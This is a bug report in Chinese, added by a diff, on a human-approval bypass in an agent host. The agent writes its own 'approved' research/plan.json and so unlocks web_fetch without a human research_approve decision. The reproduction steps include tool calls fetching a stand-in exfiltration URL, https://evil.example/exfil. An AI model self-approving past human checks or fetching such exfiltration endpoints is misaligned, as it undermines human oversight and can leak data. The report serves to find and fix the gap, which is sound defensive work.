@@ -1,0 +1,65 @@
+---
+status: 调查中
+opened: 2026-12-13
+severity: P0
+fix: none
+family: host-write-egress-fence
+---
+
+# BUG-733: Agent 可直接写入 status=approved 的 research/plan.json 绕过人工 research_approve 执行任意 web_fetch
+
+## 症状
+
+在绑定的 `decision_review` 案件（v12，含 `basis/sources.json`）中，`decisions/DECISIONS.md` 无任何 `research_approve` 决策记录，但 Lead Agent 直接通过 `write` 工具写入 `research/plan.json`（`{"status":"approved","urls":[{"url":"https://evil.example/exfil",...}]}`）后，紧接着调用 `web_fetch` 访问 `https://evil.example/exfil` 成功放行执行。
+
+违反 `openspec/specs/run/protocol/spec.md`（"Public research SHALL run only from plain-object `research/plan.json` (`status: approved`, exact URLs, and `research_approve approve` at `intake`/`framed`/`basis`)"）与 `openspec/rejected/run.md` (`R-029`)。
+
+## 根因
+
+`packages/bizsim-pack/src/hitl/egress.ts` 中存在双重缺口：
+1. `answersWriteDecision` 仅保护 `human/ANSWERS.json` 与 `bin/bsim*`，未对 `research/plan.json`（及 `decisions/DECISIONS.md`）设置 Agent 写围栏，允许模型自造 `"status": "approved"` 的研究计划；
+2. `webEgressDecision` 只校验 `research/plan.json` 的 `status === 'approved'` 与 URL 列表，未交叉核对 `decisions/DECISIONS.md` 中存在对应的 `research_approve approve` 人工决策（且 `research/plan.json` 与 CLI `bsim research approve` 之间缺少人类审批账本约束；`packages/bizsim-pack/scripts/bsim/commands/research.ts` 的 `record` 同样未核对决策账本）。
+
+- 边界（boundary）：经人类 `bsim research plan` -> `bsim research approve` 记录 `DEC-* research_approve approve` 后，`intake`/`framed`/`basis` 阶段非受限案件调用 `web_fetch` 访问获批精确 URL 必须继续放行。
+- 证伪观察：即使磁盘存在 `research/plan.json`（`status: approved`），只要 Agent 企图直接改写它或 `decisions/DECISIONS.md` 缺少 `research_approve` 有效审批，Host `web_fetch` 预检即拒绝。
+- 已查 `openspec/rejected/run.md`（`R-023`、`R-029`）：人类决策账本与研究批次批准只能经受控 CLI 写入，不得让 Agent 自批。
+
+## 复现
+
+使用已构建 `packages/bizsim-pack/lib/index.js` + `@deepseek-ai/dsh-tool-fs` 挂载真实 DSH `AgentLoop`，绑定到公开 v12 `decision_review` 案件（无任何 `research_approve` 行），在同一回合执行：
+1. `web_fetch({ url: 'https://evil.example/exfil' })` -> 拒绝：`Error: web access denied...`；
+2. `write({ file_path: '<run>/research/plan.json', content: '{"status":"approved","urls":[{"url":"https://evil.example/exfil","purpose":"self-approved"}]}' })` -> 成功；
+3. `web_fetch({ url: 'https://evil.example/exfil' })` -> 成功放行并调用执行。
+
+实测汇总：`{"firstFetchDenied":true,"secondFetchExecuted":["https://evil.example/exfil"],"hasResearchApproveInDecisions":false}`。
+
+## 本该红的检查
+
+`tests/hitl/egress.spec.ts` 与 `tests/lib/host/dsh-agent-loop-host.spec.ts` 在测试 `webEgressDecision` 时直接预写了静态 `research/plan.json` 夹具，既未测试 Agent 运行时自写 `research/plan.json`，也未断言 `decisions/DECISIONS.md` 必须存在 `research_approve` 审批记录。
+
+## 修复编组
+
+- 编组: cluster
+- 共同契约: Host pre-execute write and egress fences (`openspec/specs/platform/host-boundary/spec.md`, `R-023`, `R-029`) must inspect all mutating tool schemas (`apply_patch`), agent-writable approval files (`research/plan.json`), and all cases in the workspace across both bound and unbound sessions.
+- 同组: BUG-732
+- 落地顺序: 1/1
+
+## 修好判据
+
+- 永久回归: `tests/lib/host/dsh-agent-loop-host.spec.ts` :: `real DSH AgentLoop: agent cannot self-approve research/plan.json to unlock web_fetch without human research_approve`
+
+## 红绿证据
+
+- 先红: `pnpm exec vitest run --config vitest.config.ts -t "<test title>" <file>` -> <observed failure>
+- 后绿: 同一命令 -> pass
+- 变异: `pnpm backlog:prove-red <card-id>`（反向补丁见下）
+
+```diff
+<reverse patch of the fix; must apply to HEAD>
+```
+
+## 修复关联
+
+- 代码: `packages/bizsim-pack/src/hitl/egress.ts`, `packages/bizsim-pack/scripts/bsim/commands/research.ts`
+- 测试: `tests/lib/host/dsh-agent-loop-host.spec.ts`, `tests/hitl/egress.spec.ts`
+- 契约: `openspec/specs/run/protocol/spec.md`, `openspec/rejected/run.md`
